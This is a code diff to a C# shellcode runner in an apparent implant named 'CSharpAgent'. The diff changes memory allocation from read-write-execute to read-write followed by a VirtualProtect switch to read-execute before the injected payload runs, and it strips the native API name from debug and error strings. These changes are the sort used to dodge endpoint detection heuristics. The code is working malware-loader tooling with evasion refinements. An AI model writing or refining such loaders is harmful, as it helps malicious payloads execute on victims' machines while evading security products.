@@ -5,6 +5,10 @@ namespace CSharpAgent
 {
     internal static class ShellcodeRunner
     {
+        private const uint CommitReserve = 0x1000 | 0x2000;  // MEM_COMMIT | MEM_RESERVE
+        private const uint PageReadWrite = 0x04;
+        private const uint PageExecuteRead = 0x20;
+
         internal static void RunPayload(byte[] bytes)
         {
             // DIAGNOSTIC popups on every inject step ([inj n]): a crash inside a native call or
@@ -36,24 +40,34 @@ namespace CSharpAgent
             UIntPtr regionSize = (UIntPtr)bytes.Length;
 
 #if DEBUG
-            Diag.Show("[inj 5] alloc", "NtAllocateVirtualMemory — commit+reserve " + bytes.Length + " bytes RWX");
+            Diag.Show("[inj 5] alloc", "virtual memory — commit+reserve " + bytes.Length + " bytes RW");
 #endif
             var nt = ntdll.NtAllocateVirtualMemory(
                 new IntPtr(-1),
                 ref pMemory,
                 IntPtr.Zero,
                 ref regionSize,
-                0x1000 | 0x2000,
-                0x40
+                CommitReserve,
+                PageReadWrite
             );
 #if DEBUG
             Diag.Show("[inj 6] alloc result", "NTSTATUS 0x" + ((uint)nt).ToString("X8") +
                 " — base " + Diag.Hex(pMemory) + ", region " + regionSize.ToUInt64() + " bytes");
 #endif
             if (pMemory == IntPtr.Zero)
-                throw new InvalidOperationException("NtAllocateVirtualMemory failed — NTSTATUS 0x" + ((uint)nt).ToString("X8"));
+                throw new InvalidOperationException("memory allocation failed — NTSTATUS 0x" + ((uint)nt).ToString("X8"));
 
             Marshal.Copy(bytes, 0, pMemory, bytes.Length);
+
+            // The payload is copied into writable memory and switched to read-only executable
+            // before the first call, so it is never writable and executable at the same time.
+            // This relies on the injected agent never writing to its own image.
+            uint previousProtect;
+            if (!k32.VirtualProtect(pMemory, regionSize, PageExecuteRead, out previousProtect))
+                throw new InvalidOperationException("memory protection change failed — Win32 error " + Marshal.GetLastWin32Error());
+#if DEBUG
+            Diag.Show("[inj 6b] protect", "RW (0x" + previousProtect.ToString("X") + ") -> RX: the payload region is read-only executable");
+#endif
 
             if (isArm64)
                k32.FlushInstructionCache(new IntPtr(-1), pMemory, (UIntPtr)bytes.Length);
